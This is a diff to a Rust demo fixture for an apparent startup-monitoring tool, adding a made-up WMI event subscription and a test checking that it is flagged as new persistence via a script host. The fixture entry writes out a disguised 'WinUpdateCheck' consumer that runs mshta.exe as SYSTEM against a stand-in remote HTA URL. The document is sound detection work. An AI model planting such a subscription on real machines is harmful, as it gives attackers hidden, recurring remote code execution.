@@ -1,7 +1,7 @@
 //! A made-up computer for `bootwatch demo`: a baseline and a later check, showing each kind
 //! of change. Nothing is read from this computer.
 
-use crate::model::{Entry, FileInfo, Kind, SNAPSHOT_SCHEMA, Signature, Snapshot};
+use crate::model::{Entry, FileInfo, Kind, SNAPSHOT_SCHEMA, Signature, Snapshot, WINDOWS_KINDS};
 
 fn file(path: &str, sha: &str, sig: Signature) -> Option<FileInfo> {
     Some(FileInfo {
@@ -59,6 +59,8 @@ fn snapshot(at: &str, entries: Vec<Entry>) -> Snapshot {
         elevated: true,
         entries,
         gaps: Vec::new(),
+        sources: Some(WINDOWS_KINDS.to_vec()),
+        incomplete: Vec::new(),
     }
 }
 
@@ -149,13 +151,28 @@ pub fn snapshots() -> (Snapshot, Snapshot) {
             Signature::Unsigned,
         ),
     );
+    let mut wmi = entry(
+        Kind::WmiSubscription,
+        r"WMI root\subscription",
+        "WinUpdateCheck",
+        r"C:\Windows\System32\mshta.exe http://updates.example.net/c.hta",
+        Some(
+            "CommandLineEventConsumer; runs as SYSTEM; when: SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' (filter WinUpdateCheck)",
+        ),
+        file(
+            r"C:\Windows\System32\mshta.exe",
+            "m1",
+            signed("Microsoft Windows"),
+        ),
+    );
+    wmi.definition = Some("9f".repeat(32));
     let baseline = snapshot(
         "2026-11-02T09:00:00Z",
         vec![defender.clone(), chat_old, backup_old, printer],
     );
     let now = snapshot(
         "2026-12-12T09:00:00Z",
-        vec![defender, chat_new, backup_new, updater, service],
+        vec![defender, chat_new, backup_new, updater, service, wmi],
     );
     (baseline, now)
 }
@@ -182,5 +199,14 @@ mod tests {
                 .iter()
                 .any(|c| c.flags.iter().any(|f| f.contains("encoded")))
         );
+        let wmi = d
+            .changes
+            .iter()
+            .find(|c| c.entry.kind == Kind::WmiSubscription)
+            .unwrap();
+        assert_eq!(wmi.change, ChangeKind::New);
+        assert!(wmi.flags.iter().any(|f| f.contains("persistence")));
+        assert!(wmi.flags.iter().any(|f| f.contains("script host")));
+        assert!(d.notes.is_empty(), "{:?}", d.notes);
     }
 }
